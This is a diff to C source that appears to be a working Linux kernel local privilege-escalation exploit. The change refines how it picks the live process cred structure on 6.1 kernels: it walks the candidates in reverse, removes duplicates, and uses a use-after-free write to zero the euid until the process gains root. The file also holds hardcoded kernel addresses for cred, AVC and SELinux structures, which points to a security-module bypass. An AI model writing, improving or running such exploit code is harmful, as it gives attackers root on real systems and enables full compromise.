@@ -55,6 +55,7 @@
 #define TIMER_REQ        0x180ULL
 #define CRED_LINK        0xffffffc080157860ULL
 #define CRED_REQ         0xb8ULL
+#define CRED_TRY_LAST    0
 #define AVC_LINK         0xffffffc08022c23cULL
 #define SELINUX_LINK     0xffffffc08299a6f0ULL
 
@@ -953,19 +954,36 @@ int main(int argc, char **argv) {
         return 0;
     }
 
-    /* Find the live cred with a zero write at euid/egid (cred+0x18). */
+    /* Find the live cred with a zero write at euid/egid (cred+0x18).
+     * On 6.1 the trace can contain both the fork cred and the exec cred;
+     * the exec cred is allocated last and is the live one.  CRED_TRY_LAST
+     * walks the candidate list in reverse so the first write targets it.
+     * Duplicate pointers are collapsed to avoid writing a stale cred more
+     * than once. */
+    uint64_t order[24];
+    int no = 0;
+    for (int i = 0; i < nc && no < 24; i++) {
+        int k = CRED_TRY_LAST ? (nc - 1 - i) : i;
+        int dup = 0;
+        for (int j = 0; j < no; j++)
+            if (order[j] == creds[k]) { dup = 1; break; }
+        if (!dup) order[no++] = creds[k];
+    }
     uint64_t live = 0;
-    for (int k = 0; k < nc && !live; k++) {
-        int tries = k == 0 ? 4 : 2;
+    for (int i = 0; i < no && !live; i++) {
+        int tries = i == 0 ? 4 : 2;
         for (int t = 0; t < tries && !live; t++) {
             uint32_t eu = 0xffffffffu;
-            if (direct_uaf_write(creds[k] + CRED_EUID, 1) < 0)
+            P("[*] cand %d/%d try %d target=%#llx\n",
+              i + 1, no, t + 1,
+              (unsigned long long)(order[i] + CRED_EUID));
+            if (direct_uaf_write(order[i] + CRED_EUID, 1) < 0)
                 continue;
             if (cmd_euid(go, st, &eu) != 0)
                 break;
-            P("[*] cand %d/%d try %d euid=%u\n", k + 1, nc, t + 1, eu);
+            P("[*] cand %d/%d try %d euid=%u\n", i + 1, no, t + 1, eu);
             if (eu == 0)
-                live = creds[k];
+                live = order[i];
         }
     }
     if (!live) {
